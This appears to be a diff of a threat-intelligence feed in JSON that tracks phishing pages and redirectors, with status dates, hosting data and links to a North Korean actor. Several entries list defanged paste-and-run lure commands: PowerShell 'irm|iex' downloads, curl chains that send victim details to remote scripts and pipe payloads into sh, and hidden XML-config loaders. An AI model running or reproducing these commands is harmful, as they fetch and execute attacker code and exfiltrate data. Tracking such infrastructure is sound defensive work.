+     "last_seen": "2026-12-24"
     }
    ],
    "actor": "dprk",
@@ -37933,7 +37934,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://barqpeptidesuae.com/",
@@ -37951,7 +37952,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-12-20",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     },
     {
      "ip": "92.113.23.180",
@@ -37966,7 +37967,7 @@
      "host": "barqpeptidesuae.com",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -37998,7 +37999,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-19",
-   "last_seen": "2026-12-22",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://barracuda-larne.co.uk/",
@@ -38016,7 +38017,7 @@
      "asn": "AS8560",
      "org": "IONOS-AS IONOS SE, DE",
      "first_seen": "2026-10-19",
-     "last_seen": "2026-12-22"
+     "last_seen": "2026-12-24"
     },
     {
      "ip": "2a00:da00:100f:f000::200",
@@ -38031,7 +38032,7 @@
      "host": "barracuda-larne.co.uk",
      "status": "online",
      "first_seen": "2026-10-19",
-     "last_seen": "2026-12-22"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -38338,7 +38339,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://baskervilleparsons.com/",
@@ -38356,7 +38357,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -38364,7 +38365,7 @@
      "host": "baskervilleparsons.com",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -38613,7 +38614,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://bats2.com/",
@@ -38631,7 +38632,7 @@
      "asn": "AS398787",
      "org": "GO-DADDY-COM-LLC - GoDaddy.com, LLC, US",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -38639,7 +38640,7 @@
      "host": "bats2.com",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -41207,7 +41208,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://befitsnatic.com/",
@@ -41225,7 +41226,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-12-20",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     },
     {
      "ip": "2a02:4780:42:bbb2:2c1d:c1ad:466b:e4c1",
@@ -41240,7 +41241,7 @@
      "host": "befitsnatic.com",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -41911,22 +41912,22 @@
      "last_seen": "2026-11-05"
     }
    ],
-   "actor": null,
-   "actor_link": null,
+   "actor": "dprk",
+   "actor_link": "linked",
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'browser[.]older-codes[.]beer/[id]'|iex",
-    "irm 'id-verfied.boats/[id]'|iex;"
+    "curl -sL -d \"id=a2b65b12-670c-4da3-9c9a-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fbencami.com%2F&os=Mac%2015&lastVisitAt=2026-12-24T03%3A03%3A21.763Z&lastShellAt=2026-12-24T03%3A03%3A21.763Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
+    "fingerprint-veri.info",
     "browser.older-codes.beer",
     "ncheck-brows.beer",
     "id-verfied.boats",
     "codes-veri.beer"
    ],
    "lure_from": [
-    "jscdncloude.beer",
     "codes.caffe-img.com",
     "browse-cloud.codes",
     "browse-login.info"
@@ -42455,7 +42456,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-26",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://bergiemedia.com/",
@@ -42473,7 +42474,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -42481,7 +42482,7 @@
      "host": "bergiemedia.com",
      "status": "online",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -43027,11 +43028,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-28",
    "last_seen": "2026-10-28",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-24",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://besthopeacademy.co.za/",
    "brand": null,
    "product": null,
@@ -43053,7 +43054,7 @@
    "hosts": [
     {
      "host": "besthopeacademy.co.za",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-28",
      "last_seen": "2026-10-28"
     }
@@ -45886,7 +45887,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://bitetheroad.com/",
@@ -45904,7 +45905,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -45912,7 +45913,7 @@
      "host": "bitetheroad.com",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -47470,11 +47471,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-28",
    "last_seen": "2026-10-28",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-24",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://blackhorses.co.za/",
    "brand": null,
    "product": null,
@@ -47496,7 +47497,7 @@
    "hosts": [
     {
      "host": "blackhorses.co.za",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-28",
      "last_seen": "2026-10-28"
     }
@@ -49388,8 +49389,8 @@
      "last_seen": "2026-12-24"
     }
    ],
-   "actor": null,
-   "actor_link": null,
+   "actor": "dprk",
+   "actor_link": "linked",
    "commands": [
     "curl -sL -d \"id=fb522130-efbd-4c70-bd01-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww.bo-hang.com%2F&os=Mac%2015&lastVisitAt=2026-12-24T01%3A42%3A38.684Z&lastShellAt=2026-12-24T01%3A42%3A38.684Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]blog/u/8ecec3ba\" | sh",
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
@@ -50942,9 +50943,9 @@
    ],
    "connects_to": [
     "hagosuro.lc",
+    "prediyama.icu",
     "xorados.com",
     "trek-72.com",
-    "prediyama.icu",
     "lepafonso.bz",
     "t-trustresnew.com",
     "j7tracker.gb.net",
@@ -51279,7 +51280,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://bpc-lb.com/",
@@ -51297,7 +51298,7 @@
      "asn": "AS24940",
      "org": "HETZNER-AS Hetzner Online GmbH, DE",
      "first_seen": "2026-11-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -51305,7 +51306,7 @@
      "host": "bpc-lb.com",
      "status": "online",
      "first_seen": "2026-11-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": "dprk",
@@ -52770,7 +52771,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-11-02",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://britmagazine.co.uk/",
@@ -52788,7 +52789,7 @@
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-02",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     },
     {
      "ip": "188.114.96.3",
@@ -52817,7 +52818,7 @@
      "host": "britmagazine.co.uk",
      "status": "online",
      "first_seen": "2026-11-02",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -56505,7 +56506,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://caffetruzzi.it/",
@@ -56523,7 +56524,7 @@
      "asn": "AS52030",
      "org": "SERVERPLAN-AS Server Plan S.r.l., IT",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -56531,7 +56532,7 @@
      "host": "caffetruzzi.it",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -57646,7 +57647,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://camericanisblessed.com/",
@@ -57664,7 +57665,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-12-20",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     },
     {
      "ip": "92.113.23.90",
@@ -57679,7 +57680,7 @@
      "host": "camericanisblessed.com",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -59181,8 +59182,8 @@
    "connects_to": [
     "hagosuro.lc",
     "lepafonso.bz",
-    "xorados.com",
     "prediyama.icu",
+    "xorados.com",
     "trek-72.com",
     "trustchecknes.com",
     "j7tracker.gb.net",
@@ -61108,7 +61109,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-30",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://casinosverified.com/",
@@ -61126,7 +61127,7 @@
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -61134,7 +61135,7 @@
      "host": "casinosverified.com",
      "status": "online",
      "first_seen": "2026-10-30",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -61401,8 +61402,7 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "(irm 'hxxps[:]//t-trustrest[.]com/govnologi/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex",
-    "(irm 'hxxps[:]//t-trustrest[.]com/govnologi/[id]' -UserAgent 'WUA/3171944456' -Headers @{'X-WUA'='3171944456'} -TimeoutSec 45)|iex"
+    "(irm 'hxxps[:]//t-trustrest[.]com/govnologi/[id]' -UserAgent 'WUA/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|iex"
    ],
    "connects_to": [
     "t-trustrest.com"
@@ -63035,8 +63035,8 @@
      "last_seen": "2026-12-24"
     }
    ],
-   "actor": null,
-   "actor_link": null,
+   "actor": "dprk",
+   "actor_link": "linked",
    "commands": [
     "curl -sL -d \"id=dd8158c4-8c35-42ec-a914-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fcehis.in%2F&os=Mac%2015&lastVisitAt=2026-12-24T01%3A42%3A27.597Z&lastShellAt=2026-12-24T01%3A42%3A27.597Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
@@ -64616,8 +64616,8 @@
     "interseq.at",
     "cloudeccentric.cc",
     "newhurodl.org",
-    "efreitorher.org",
     "sjkol.cc",
+    "efreitorher.org",
     "yaebaltakuyusety.com",
     "pakistanskimalchik.org",
     "yaebalciganovvjopu.org",
@@ -69170,7 +69170,7 @@
    "role": "Phishing page",
    "status": "offline",
    "first_seen": "2026-10-29",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-23",
    "offline_since": "2026-12-23",
    "url": "https://www.clinicwiseai.com/",
@@ -69188,7 +69188,7 @@
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-12-20",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     },
     {
      "ip": "104.21.62.248",
@@ -69217,7 +69217,7 @@
      "host": "www.clinicwiseai.com",
      "status": "offline",
      "first_seen": "2026-10-29",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -69965,8 +69965,8 @@
    "dns": "reddomains.org",
    "ip": "159.195.236.14",
    "asn": "AS214996",
-   "org": "netcup GmbH",
-   "country": "US",
+   "org": "netcup netcup GmbH, DE",
+   "country": "DE",
    "ips": [
     {
      "ip": "159.195.236.14",
@@ -84784,11 +84784,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-27",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-23",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://dent-remover-me72fq9r4p.live-website.com/",
    "brand": null,
    "product": null,
@@ -84810,7 +84810,7 @@
    "hosts": [
     {
      "host": "dent-remover-me72fq9r4p.live-website.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-27",
      "last_seen": "2026-10-29"
     }
@@ -86792,11 +86792,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-20",
    "last_seen": "2026-12-08",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-24",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://diamondsolarusa.com/",
    "brand": null,
    "product": null,
@@ -86818,7 +86818,7 @@
    "hosts": [
     {
      "host": "diamondsolarusa.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-20",
      "last_seen": "2026-12-08"
     }
@@ -87637,7 +87637,7 @@
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
     "curl -sL -d \"POSTDATA\" \"hxxps[:]//script[.]google[.][encoded]\"",
-    "curl -sL -d \"id=12d33cd2-f5fc-403d-bd22-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fdlr.digistarr.com%2F&os=Mac%2015&lastVisitAt=2026-12-22T10%3A31%3A27.267Z&lastShellAt=2026-12-22T10%3A31%3A27.267Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]blog/u/8ecec3ba\" | sh"
+    "curl -sL -d \"id=fdefe7b0-3f2d-4169-9e53-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fdlr.digistarr.com%2F&os=Mac%2015&lastVisitAt=2026-12-24T02%3A35%3A27.557Z&lastShellAt=2026-12-24T02%3A35%3A27.557Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]blog/u/8ecec3ba\" | sh"
    ],
    "connects_to": [
     "softify.lat",
@@ -87645,8 +87645,8 @@
     "softify.blog"
    ],
    "lure_from": [
-    "codes-veri.beer",
     "browser.older-codes.beer",
+    "codes-veri.beer",
     "browse-login.info",
     "browse-gh-codes.beer",
     "cloflare-codes.beer"
@@ -87852,10 +87852,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//abonitescorp[.]com/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//abonitescorp[.]com/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";",
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//visual-studio[.]info/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
    ],
    "connects_to": [
-    "abonitescorp.com"
+    "abonitescorp.com",
+    "visual-studio.info"
    ],
    "lure_from": [
     "cloudflare-eth.com"
@@ -89601,11 +89603,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-01",
    "last_seen": "2026-11-01",
    "last_online": "2026-12-24",
-   "offline_since": null,
+   "offline_since": "2026-12-24",
    "url": "https://www.doenenleren.nl/",
    "brand": null,
    "product": null,
@@ -89627,7 +89629,7 @@
    "hosts": [
     {
      "host": "www.doenenleren.nl",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-01",
      "last_seen": "2026-11-01"
     }
@@ -89817,11 +89819,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-24",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://dolphinpoint.co.za/",
    "brand": null,
    "product": null,
@@ -89843,7 +89845,7 @@
    "hosts": [
     {
      "host": "dolphinpoint.co.za",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -93235,10 +93237,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//abonitescorp[.]com/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//abonitescorp[.]com/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";",
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//visual-studio[.]info/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
    ],
    "connects_to": [
-    "abonitescorp.com"
+    "abonitescorp.com",
+    "visual-studio.info"
    ],
    "lure_from": [
     "cloudflare-eth.com"
@@ -95162,10 +95166,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//abonitescorp[.]com/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//abonitescorp[.]com/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";",
+    "powershell -WindowStyle Minimized -NoProfile -Command \"$x=New-Object System.Xml.XmlDocument;$x.Load('hxxps[:]//visual-studio[.]info/app/config.xml');& ([scriptblock]::Create($x.config.command.InnerText)) 2>`$null\";"
    ],
    "connects_to": [
-    "abonitescorp.com"
+    "abonitescorp.com",
+    "visual-studio.info"
    ],
    "lure_from": [
     "cloudflare-eth.com"
@@ -98683,11 +98689,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-19",
    "last_seen": "2026-11-29",
    "last_online": "2026-12-24",
-   "offline_since": null,
+   "offline_since": "2026-12-24",
    "url": "https://www.nazimco.elitewerks.com/",
    "brand": null,
    "product": null,
@@ -98709,13 +98715,13 @@
    "hosts": [
     {
      "host": "nazimco.elitewerks.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-19",
      "last_seen": "2026-11-27"
     },
     {
      "host": "www.nazimco.elitewerks.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-25",
      "last_seen": "2026-11-29"
     }
@@ -100287,7 +100293,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-12-21",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://emupa.com/",
@@ -100305,7 +100311,7 @@
      "asn": "AS54641",
      "org": "IMH-IAD - InMotion Hosting, Inc., US",
      "first_seen": "2026-12-21",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -100313,7 +100319,7 @@
      "host": "emupa.com",
      "status": "online",
      "first_seen": "2026-12-21",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": "dprk",
@@ -103433,7 +103439,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-10-31",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://everafterjournal.com/",
@@ -103451,7 +103457,7 @@
      "asn": "AS47583",
      "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
      "first_seen": "2026-12-20",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     },
     {
      "ip": "92.113.16.151",
@@ -103522,7 +103528,7 @@
      "host": "everafterjournal.com",
      "status": "online",
      "first_seen": "2026-10-31",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -105165,7 +105171,7 @@
    "role": "Phishing page",
    "status": "online",
    "first_seen": "2026-12-20",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://m.fafa097cb.com/",
@@ -105183,7 +105189,7 @@
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-12-20",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -105191,7 +105197,7 @@
      "host": "m.fafa097cb.com",
      "status": "online",
      "first_seen": "2026-12-20",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -105913,11 +105919,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-23",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://fark.berlin/",
    "brand": null,
    "product": null,
@@ -105939,7 +105945,7 @@
    "hosts": [
     {
      "host": "fark.berlin",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -106557,7 +106563,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-10-21",
-   "last_seen": "2026-12-23",
+   "last_seen": "2026-12-24",
    "last_online": "2026-12-24",
    "offline_since": null,
    "url": "https://fatbirdnyc.com/",
@@ -106575,7 +106581,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-10-21",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "hosts": [
@@ -106583,7 +106589,7 @@
      "host": "fatbirdnyc.com",
      "status": "online",
      "first_seen": "2026-10-21",
-     "last_seen": "2026-12-23"
+     "last_seen": "2026-12-24"
     }
    ],
    "actor": null,
@@ -107955,11 +107961,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-23",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://fenster-sanierung.info/",
    "brand": null,
    "product": null,
@@ -107981,7 +107987,7 @@
    "hosts": [
     {
      "host": "fenster-sanierung.info",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -108054,11 +108060,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-23",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://ferienhaus-am-steinberg.de/",
    "brand": null,
    "product": null,
@@ -108080,7 +108086,7 @@
    "hosts": [
     {
      "host": "ferienhaus-am-steinberg.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -108100,11 +108106,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-23",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://ferienwohnung-eiderente-werdum.de/",
    "brand": null,
    "product": null,
@@ -108126,7 +108132,7 @@
    "hosts": [
     {
      "host": "ferienwohnung-eiderente-werdum.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -108146,11 +108152,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-23",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://ferienwohnung-gutmann.de/",
    "brand": null,
    "product": null,
@@ -108172,7 +108178,7 @@
    "hosts": [
     {
      "host": "ferienwohnung-gutmann.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -108576,11 +108582,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-23",
+   "last_online": "2026-12-24",
+   "offline_since": null,
    "url": "https://feuerwehr-emersacker.de/",
    "brand": null,
    "product": null,
@@ -108602,7 +108608,7 @@
    "hosts": [
     {
      "host": "feuerwehr-emersacker.de",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -113365,11 +113371,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-30",
    "last_seen": "2026-12-03",
-   "last_online": "2026-12-23",
-   "offline_since": "2026-12-24",
+   "last_online": "2026-12-24",
+   "offline_since": null,
